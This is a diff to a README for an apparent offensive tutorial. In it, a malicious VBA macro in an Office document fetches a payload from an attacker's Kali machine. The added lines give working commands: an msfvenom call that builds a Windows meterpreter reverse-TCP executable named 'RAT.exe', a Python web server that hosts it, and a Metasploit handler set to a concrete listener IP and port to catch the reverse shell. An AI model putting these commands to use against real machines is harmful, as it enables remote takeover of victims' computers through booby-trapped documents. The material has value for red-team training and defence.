@@ -63,9 +63,27 @@ ErrHandler:
     MsgBox "ERROR " & Err.Number & ": " & Err.Description, vbCritical
 End Sub
 ```
-**NOTE:** Insert your kali IP address on line 10
+**NOTE:** Insert your kali IP and port on line 10  
+## VIDEO DEMO: Macro code paste in VBA  
+https://github.com/user-attachments/assets/02e4aca2-d721-43f0-8881-7875ba2ec90b
 
-## VIDEO DEMO: Macro code past in VBA  
+Generate RAT and host it:<br>
+```
+msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=<KALI_IP> LPORT=6666 -f exe > RAT.exe
+cd ~/Desktop
+python3 -m http.server 8000
+```
+Set up Metasploit listener:
+```
+msfconsole -q
+
+use exploit/multi/handler
+set payload windows/x64/meterpreter/reverse_tcp
+set LHOST 10.0.17.39
+set LPORT 6666
+exploit -j
+```
+
 ## VIDEO DEMO: Macro execution and download 
 ## VIDEO DEMO: Meterpreter session establishment
 
